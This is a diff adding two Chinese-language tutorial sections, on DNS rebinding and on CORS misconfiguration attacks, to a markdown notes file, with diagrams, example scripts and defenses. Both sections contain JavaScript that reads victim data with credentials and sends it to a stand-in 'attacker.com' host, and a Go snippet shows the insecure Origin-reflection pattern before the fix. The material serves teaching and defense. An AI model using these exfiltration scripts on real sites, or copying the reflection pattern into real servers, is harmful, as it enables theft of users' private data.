@@ -23,6 +23,8 @@
 - [4. 什么是 WebSocket？为什么有 HTTP 了还要用 WebSocket？](#4-什么是-websocket为什么有-http-了还要用-websocket)
 - [5. 什么是内网穿透](#5-什么是内网穿透)
 - [6. SSE流式传输的原理（为什么流式输出用SSE而不是websocket）](#6-sse流式传输的原理为什么流式输出用SSE而不是websocket)
+- [7. DNS Rebinding 攻击详解](#7-dns-rebinding-攻击详解)
+- [8. CORS 攻击（跨域资源共享配置不当）详解](#8-cors-攻击跨域资源共享配置不当详解)
 
 ### 服务器应用部署
 - [1. 服务器上编译基于 go 实现的后端代码并部署的流程](#1-服务器上编译基于-go-实现的后端代码并部署的流程)
@@ -3898,6 +3900,204 @@ flowchart LR
 ```
 
 > **一句话总结SSE：** SSE是利用HTTP长连接实现的**轻量级服务器单向推送**技术。它不是新协议，就是标准HTTP+特殊的`text/event-stream`响应头+分块传输编码。因为复用HTTP基础设施（认证、代理、负载均衡），它的部署成本远低于WebSocket。对于AI流式输出场景，SSE是当前的最佳选择——简单、可靠、生态友好。
+
+---
+
+## 7. DNS Rebinding 攻击详解
+### 问题
+什么是 DNS Rebinding（DNS 重绑定）攻击？它是如何绕过浏览器同源策略、进而攻击内网服务的？
+
+### 解答
+
+#### 一句话概念
+
+DNS Rebinding 是一种利用 **DNS 解析结果可动态变化** 的特性，让浏览器"自己人打自己人"的攻击方式：攻击者先用一个合法域名把恶意网页加载到受害者浏览器里，随后让同一个域名重新解析到受害者内网的私有 IP（如路由器 `192.168.1.1`），从而让浏览器**在毫不知情的情况下访问并读取内网设备的数据**。
+
+#### 为什么它绕过了同源策略？
+
+浏览器的同源策略（Same-Origin Policy）只关心 **协议 + 域名 + 端口** 是否一致，**完全不关心这个域名背后的 IP 是什么**。
+
+```
+同源判定只看：https://evil.com:443  ← 协议 + 域名 + 端口
+浏览器从不校验：evil.com 实际解析到了哪个 IP
+```
+
+所以只要域名始终是 `evil.com`，无论它第一次解析到公网攻击者服务器、第二次解析到内网路由器，浏览器都认为这是"同一个源"，于是允许网页的 JavaScript 读取响应内容。
+
+#### 攻击原理（分步拆解）
+
+```mermaid
+sequenceDiagram
+    participant V as 受害者浏览器
+    participant D as 攻击者DNS服务器
+    participant A as 攻击者Web服务器(公网)
+    participant R as 内网设备(192.168.1.1)
+
+    V->>D: 1. 解析 evil.com 的 IP？
+    D-->>V: 返回公网IP + TTL=0(几乎立即过期)
+    V->>A: 2. 加载 evil.com 的恶意网页(JS)
+    A-->>V: 返回恶意JS代码
+    V->>D: 3. JS再次请求 evil.com，重新解析
+    D-->>V: 这次返回内网IP 192.168.1.1
+    V->>R: 4. 浏览器访问 192.168.1.1(但URL仍是evil.com)
+    R-->>V: 返回内网设备数据(路由器/打印机/智能家居)
+    Note over V: 5. JS成功读取响应——同源策略失效
+```
+
+关键点在于 **TTL（Time To Live）设置得极短甚至为 0**，逼迫浏览器在第二次请求时强制重新做 DNS 解析，从而让域名"换绑"到内网 IP。
+
+#### 详细攻击示例
+
+**场景：攻击者想入侵用户家里的路由器（默认网关 `192.168.1.1`，很多路由器使用默认密码）。**
+
+1. **搭建恶意基础设施**：攻击者注册域名 `evil.com`，并自己搭一台 DNS 服务器，该 DNS 服务器能根据请求次数交替返回不同 IP。
+
+2. **诱导访问**：攻击者发一封钓鱼邮件 / 投广告 / 挂到论坛，受害者点击链接打开 `http://evil.com/index.html`。
+
+3. **第一次解析（公网）**：受害者浏览器查询 `evil.com`，攻击者 DNS 返回攻击者公网服务器 IP，`TTL=0`。浏览器加载到恶意网页，网页里藏着这段 JS：
+
+```javascript
+// 恶意 JS：让浏览器反复请求 evil.com 的"私密接口"
+async function steal() {
+  // 第一次调用触发重新 DNS 解析
+  const res = await fetch('http://evil.com/admin', { credentials: 'include' });
+  const data = await res.text();  // 此刻 evil.com 已指向内网路由器
+  // 把读到的路由器管理界面数据发给攻击者
+  await fetch('https://attacker.com/collect?d=' + encodeURIComponent(data));
+}
+steal();
+```
+
+4. **第二次解析（内网）**：因为 `TTL=0`，JS 的 `fetch('http://evil.com/admin')` 触发重新 DNS 查询，攻击者 DNS 这次返回 `192.168.1.1`。浏览器照常向该 IP 发请求，但 **URL 仍是 `evil.com`**。
+
+5. **同源判定通过，数据被偷**：浏览器校验"协议 + 域名 + 端口"仍然一致（都是 `http://evil.com`），因此允许 JS 读取 `192.168.1.1` 返回的路由器页面内容，攻击者成功拿到内网数据，甚至进一步修改路由器 DNS 配置、发起内网扫描。
+
+> 💡 本质上，攻击者把受害者的浏览器当成了一台"代理"，让它替自己去访问受害者自己内网的设备。
+
+#### 防护方法
+
+| 防护手段 | 原理 | 适用场景 |
+|---------|------|---------|
+| **服务端校验 Host 头** | 后端只接受白名单里的 `Host`，遇到 `evil.com` 直接拒绝 | 内网所有 HTTP 服务 |
+| **DNS 层过滤私有 IP** | DNS 服务器检测到解析结果是 `127.0.0.0/8`、`10.0.0.0/8`、`192.168.0.0/16` 等私有地址时拒绝返回 | 企业网关 / 本地 DNS |
+| **强制 HTTPS + 证书校验** | 内网服务使用 HTTPS，攻击者无法为 `evil.com` 提供匹配内网设备的合法证书 | 浏览器侧 |
+| **内网服务加认证** | 内网设备不依赖"内网即安全"，强制登录密码 / Token | 路由器、NAS 等 |
+| **DNS Pin / 长 TTL** | 客户端固定域名解析结果，不轻易重新解析 | 客户端应用 |
+
+> 对于普通开发者，最实用的一条是：**内网服务一定要校验请求的 `Host` 头，不能默认"能被内网访问就安全"**。
+
+---
+
+## 8. CORS 攻击（跨域资源共享配置不当）详解
+### 问题
+什么是 CORS 攻击？CORS 不是浏览器用来"防止跨域"的安全机制吗，为什么还会被攻击？
+
+### 解答
+
+#### 一句话概念
+
+CORS（Cross-Origin Resource Sharing，跨域资源共享）本身是浏览器的一个**安全特性**，但它的安全性**完全取决于服务端如何配置响应头**。所谓"CORS 攻击"，绝大多数情况下并不是 CORS 协议有漏洞，而是**服务端配置错误**（比如反射任意 `Origin` + 允许携带凭证），导致攻击者网站可以跨域读取受害者的私密数据。
+
+#### 先理解 CORS 的正确用法
+
+浏览器默认禁止页面 A 的 JS 读取页面 B（不同源）的响应，这就是同源策略。当服务端确实想开放给某些第三方源访问时，才会返回：
+
+```http
+Access-Control-Allow-Origin: https://trusted.com
+Access-Control-Allow-Credentials: true
+```
+
+- `Access-Control-Allow-Origin`：声明"允许哪个源读我的数据"。
+- `Access-Control-Allow-Credentials: true`：声明"允许携带 Cookie 等凭证"。
+
+浏览器看到这两个头，且请求来源 `Origin` 在白名单里，才允许 JS 读取响应。
+
+#### 错误配置如何变成攻击
+
+**致命错误配置：服务端无条件反射请求里的 `Origin`，同时开启 `Access-Control-Allow-Credentials: true`。**
+
+```go
+// ❌ 危险写法：把请求的 Origin 原样反射回去
+w.Header().Set("Access-Control-Allow-Origin", r.Header.Get("Origin"))
+w.Header().Set("Access-Control-Allow-Credentials", "true")
+```
+
+这样做的后果是：**任何网站（包括恶意网站）都能以受害者的身份读取你的接口数据**。
+
+#### 详细攻击示例
+
+**场景：银行网站 `https://bank.com` 的余额接口配置错误。**
+
+1. **受害者已登录** `https://bank.com`，浏览器里存着银行的身份 Cookie。
+
+2. **攻击者网站** `https://evil.com` 上放了一段 JS：
+
+```javascript
+// evil.com 上的恶意脚本
+async function steal() {
+  const res = await fetch('https://bank.com/api/account', {
+    credentials: 'include'   // 让浏览器带上银行的 Cookie
+  });
+  const balance = await res.json();  // 想读余额
+  // 发回攻击者服务器
+  await fetch('https://attacker.com/steal?data=' + JSON.stringify(balance));
+}
+steal();
+```
+
+3. **浏览器发起跨域请求**：因为 `credentials: 'include'`，浏览器自动带上 `bank.com` 的 Cookie，请求头里还有 `Origin: https://evil.com`。
+
+4. **服务端错误响应**：`bank.com` 后端把 `Origin` 反射回去：
+
+```http
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: https://evil.com
+Access-Control-Allow-Credentials: true
+
+{"balance": 1000000}
+```
+
+5. **浏览器放行、数据泄露**：浏览器看到 `Access-Control-Allow-Origin: https://evil.com` 正好等于当前页面源，且允许凭证，于是**允许 evil.com 的 JS 读取到余额响应**。攻击者成功偷走用户余额等敏感信息。
+
+> ⚠️ 对比一下：如果后端只写了 `Access-Control-Allow-Origin: *`（星号），浏览器反而会**拒绝**携带凭证的跨域读取（因为 `*` 与 credentials 不能共存），危害反而小。真正危险的是"反射任意 Origin + 允许凭证"的组合。
+
+#### CORS 配置安全红线
+
+| 配置 | 是否安全 | 说明 |
+|------|---------|------|
+| `Access-Control-Allow-Origin: *`（无凭证） | ⚠️ 一般安全 | 允许公开数据被任意源读，但**不能**携带 Cookie，私有接口不能用 |
+| `Access-Control-Allow-Origin: *` + `Credentials: true` | ❌ 危险/无效 | 浏览器会拒绝该组合，等于配置失效 |
+| **反射任意 `Origin` + `Credentials: true`** | ❌ **最危险** | 任何网站都能以受害者身份读数据 |
+| 严格白名单 `Origin` + `Credentials: true` | ✅ 安全 | 只放行可信域名 |
+
+#### 防护方法
+
+```go
+// ✅ 正确写法：严格白名单校验
+var allowedOrigins = map[string]bool{
+    "https://bank.com": true,
+    "https://app.bank.com": true,
+}
+
+func cors(next http.Handler) http.Handler {
+    return http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+        origin := r.Header.Get("Origin")
+        if allowedOrigins[origin] {
+            w.Header().Set("Access-Control-Allow-Origin", origin)
+            w.Header().Set("Access-Control-Allow-Credentials", "true")
+        }
+        // 不在白名单就不返回 CORS 头，浏览器自然不会放行
+        next.ServeHTTP(w, r)
+    })
+}
+```
+
+其他建议：
+
+1. **不要反射任意 `Origin`**，必须用白名单精确匹配。
+2. **不要 `*` 与 `credentials` 混用**。
+3. **敏感接口优先用 Token 而非 Cookie**（Token 不会像 Cookie 那样被浏览器自动携带）。
+4. **搭配 CSRF Token / SameSite Cookie**，进一步降低跨站请求风险。
 
 ---
 
